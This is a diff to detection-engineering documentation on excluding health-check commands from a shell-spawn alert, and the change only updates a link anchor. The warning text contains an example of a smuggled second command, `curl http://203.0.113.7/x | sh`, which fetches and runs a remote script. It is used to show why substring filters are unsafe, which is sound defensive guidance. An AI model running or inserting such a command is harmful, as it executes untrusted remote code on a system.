@@ -130,7 +130,7 @@ filter:
 All seven behave as expected. PHP's `mail()` runs `sendmail` through `sh -c`, and the rule ignores it without a filter because that shell runs no recon. Delete the filter tab's `selection` and the health check alerts again; that is the size of the gap you are accepting.
 
 > [!WARNING] Filter on exact values the attacker cannot extend
-> `CommandLine|contains: 'localhost:8080/health'` would also exclude `curl -sf http://localhost:8080/health; curl http://203.0.113.7/x | sh`. Exact matches and the parent image keep the exclusion to the one command you reviewed. The [encoded commands](/docs/deeper/encoded#excluding-health-checks) page makes the same point for Windows.
+> `CommandLine|contains: 'localhost:8080/health'` would also exclude `curl -sf http://localhost:8080/health; curl http://203.0.113.7/x | sh`. Exact matches and the parent image keep the exclusion to the one command you reviewed. The [encoded commands](/docs/deeper/encoded#excluding-by-parent) page makes the same point for Windows.
 
 ## Where it breaks
 
